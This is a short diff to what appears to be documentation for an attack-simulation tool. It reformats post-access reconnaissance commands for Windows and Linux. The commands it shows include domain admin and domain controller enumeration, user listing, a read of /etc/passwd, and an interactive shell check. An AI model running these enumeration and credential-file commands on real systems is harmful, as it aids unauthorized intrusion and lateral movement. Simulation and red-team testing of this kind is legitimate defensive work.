@@ -50,7 +50,7 @@ bash -ic 'id; echo cortexsim-interactive-shell-attached-svc-backup' || true
 **windows**
 
 ```bash
-powershell.exe -NoExit -Command "whoami; hostname"
+powershell.exe -NoProfile -Command "whoami; hostname"
 ```
 
 </details>
@@ -73,7 +73,11 @@ whoami; id; uname -a; hostname; ss -tunlp; cat /etc/passwd | head; curl -s --max
 **windows**
 
 ```bash
-whoami /all; net user; net group "Domain Admins" /domain; nltest /dclist:; ipconfig /all
+whoami /all
+net user
+net group "Domain Admins" /domain
+nltest /dclist:
+ipconfig /all
 ```
 
 </details>
